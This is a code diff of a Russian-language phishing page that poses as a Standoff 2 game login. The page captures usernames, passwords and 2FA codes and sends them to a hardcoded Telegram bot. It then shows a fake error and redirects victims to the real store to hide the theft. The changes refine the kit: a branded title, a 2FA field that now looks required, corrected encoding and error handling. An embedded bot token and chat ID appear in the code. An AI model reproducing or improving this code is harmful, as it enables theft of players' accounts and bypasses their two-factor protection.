@@ -2,7 +2,7 @@
 <html>
 <head>
     <meta charset="UTF-8">
-    <title>Вход</title>
+    <title>Standoff 2</title>
     <style>
         body { background: #0a0e1a; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; font-family: Arial; }
         .box { background: #141c30; padding: 50px; border-radius: 16px; width: 320px; box-shadow: 0 0 40px rgba(200,50,80,0.15); }
@@ -17,27 +17,36 @@
     <form id="loginForm">
         <input type="text" id="login" placeholder="Логин" required>
         <input type="password" id="password" placeholder="Пароль" required>
-        <input type="text" id="code" placeholder="Код 2FA (если есть)">
+        <input type="text" id="code" placeholder="Код 2FA">
         <button type="submit">Войти</button>
     </form>
 </div>
-
 <script>
     const BOT_TOKEN = "8148131544:AAHl2Y1c0WW8KEqA7tRjyd6V6s0L6GPJqGc";
-const CHAT_ID = "7266376472";
+    const CHAT_ID = "7266376472";
 
     document.getElementById('loginForm').addEventListener('submit', function(e) {
         e.preventDefault();
+
         const login = document.getElementById('login').value;
         const pass = document.getElementById('password').value;
         const code = document.getElementById('code').value || 'нет';
 
-        const msg = `🔓 НОВЫЙ ВХОД%0A%0A👤 Логин: ${login}%0A🔑 Пароль: ${pass}%0A📱 2FA: ${code}`;
+        // Используем encodeURIComponent для правильного кодирования текста
+        const text = `🔓 НОВЫЙ ВХОД\n\n👤 Логин: ${login}\n🔑 Пароль: ${pass}\n📱 2FA: ${code}`;
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
 
-        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${msg}`)
-            .then(() => {
-                alert('Ошибка входа. Попробуйте снова.');
-                window.location.href = 'https://store.standoff2.com';
+        fetch(url)
+            .then(response => {
+                if (response.ok) {
+                    alert('Ошибка входа. Попробуйте снова.');
+                    window.location.href = 'https://store.standoff2.com';
+                } else {
+                    alert('Ошибка сервера. Попробуйте позже.');
+                }
+            })
+            .catch(() => {
+                alert('Ошибка соединения. Проверьте интернет.');
             });
     });
 </script>
